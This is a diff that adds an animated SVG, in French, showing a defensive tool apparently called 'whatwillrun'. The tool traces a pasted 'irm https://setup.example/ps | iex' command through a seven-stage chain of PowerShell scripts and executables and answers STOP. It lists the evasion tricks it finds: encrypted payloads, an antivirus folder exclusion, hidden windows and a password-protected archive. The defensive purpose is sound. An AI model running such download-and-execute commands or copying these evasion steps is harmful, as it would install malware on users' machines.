@@ -1,0 +1,21 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 870 513" role="img" xml:lang="fr"><title>whatwillrun suit une commande collée sur sept étapes, jusqu&#x27;à un programme, et répond STOP</title><style>text{font:13px ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace;fill:#d7dae0}.b{font-weight:600;fill:#fff}.d{fill:#8b93a1}.u{fill:#7fb0e0}.w{fill:#f0b95a}.s{font-weight:700;fill:#fff}path{fill:none;stroke:#6b7382}.r{animation:r .35s both}@keyframes r{from{opacity:0}}.t{animation:t 1.1s steps(40) .2s both}@keyframes t{from{clip-path:inset(0 100% 0 0)}to{clip-path:inset(0 0 0 0)}}@media(prefers-reduced-motion:reduce){.r,.t{animation:none}}</style><rect width="870" height="513" rx="8" fill="#14171e"/>
+<g class="t"><text x="28.0" y="44" class="d">&gt;</text><text x="43.7" y="44" class="n">whatwillrun "irm https://setup.example/ps | iex"</text></g>
+<g class="r" style="animation-delay:1.6s"><rect x="28" y="72" width="47.0" height="21" fill="#c8323c"/><text x="35.8" y="86" class="s">STOP</text><text x="82.8" y="86" class="n">Ne lancez pas ça.</text></g>
+<g class="r" style="animation-delay:1.72s"><text x="28.0" y="128" class="b">Ce qui va s'exécuter</text></g>
+<g class="r" style="animation-delay:2.19s"><text x="51.5" y="149" class="d">1.</text><text x="75.0" y="149" class="n">votre commande</text></g>
+<g class="r" style="animation-delay:2.66s"><path d="M78.9 155V166h7.8"/><text x="51.5" y="170" class="d">2.</text><text x="90.6" y="170" class="n">ps (script PowerShell)</text><text x="443.0" y="170" class="d">824 o</text></g>
+<g class="r" style="animation-delay:2.78s"><text x="90.6" y="191" class="u">https://setup.example/ps</text></g>
+<g class="r" style="animation-delay:3.25s"><path d="M94.6 197V208h7.8"/><text x="51.5" y="212" class="d">3.</text><text x="106.3" y="212" class="w">script PowerShell caché à l'intérieur</text><text x="443.0" y="212" class="d">185 o</text></g>
+<g class="r" style="animation-delay:3.72s"><path d="M110.2 218V229h7.8"/><text x="51.5" y="233" class="d">4.</text><text x="122.0" y="233" class="n">update.ps1 (script PowerShell)</text><text x="443.0" y="233" class="d"><tspan class="w">en administrateur</tspan>, <tspan class="w">dans une fenêtre cachée</tspan>, 848 o</text></g>
+<g class="r" style="animation-delay:3.84s"><text x="122.0" y="254" class="u">https://setup.example/encrypted/update.ps1</text></g>
+<g class="r" style="animation-delay:4.31s"><path d="M125.9 260V271h7.8"/><text x="51.5" y="275" class="d">5.</text><text x="137.6" y="275" class="w">script PowerShell caché à l'intérieur</text><text x="443.0" y="275" class="d">522 o</text></g>
+<g class="r" style="animation-delay:4.78s"><path d="M141.5 281V292h7.8"/><text x="51.5" y="296" class="d">6.</text><text x="153.3" y="296" class="n">7za.exe (programme)</text><text x="443.0" y="296" class="d">102 o, <tspan class="w">inconnu de VirusTotal</tspan></text></g>
+<g class="r" style="animation-delay:4.90s"><text x="153.3" y="317" class="u">https://setup.example/encrypted/7za.exe</text></g>
+<g class="r" style="animation-delay:5.37s"><path d="M141.5 281V334h7.8"/><text x="51.5" y="338" class="d">7.</text><text x="153.3" y="338" class="n">1.exe (programme)</text><text x="443.0" y="338" class="d">214 o, <tspan class="w">inconnu de VirusTotal</tspan>, dans 1.zip</text></g>
+<g class="r" style="animation-delay:5.49s"><text x="153.3" y="359" class="u">https://setup.example/encrypted/1.zip</text></g>
+<g class="r" style="animation-delay:5.61s"><text x="28.0" y="401" class="b">Pourquoi</text></g>
+<g class="r" style="animation-delay:5.73s"><text x="43.7" y="422" class="n">- contient du code chiffré, avec sa clé, qui est déchiffré puis lancé (étape 2, ligne 1)</text></g>
+<g class="r" style="animation-delay:5.85s"><text x="43.7" y="443" class="n">- demande à l'antivirus d'ignorer un dossier, puis lance un programme depuis ce dossier (étape 5, ligne 8)</text></g>
+<g class="r" style="animation-delay:5.97s"><text x="43.7" y="464" class="n">- se lance dans une fenêtre cachée (étape 3, ligne 1)</text></g>
+<g class="r" style="animation-delay:6.09s"><text x="43.7" y="485" class="n">- ouvre une archive dont le mot de passe est dans le script, ce qui aveugle l'antivirus (étape 5, ligne 8)</text></g>
+</svg>
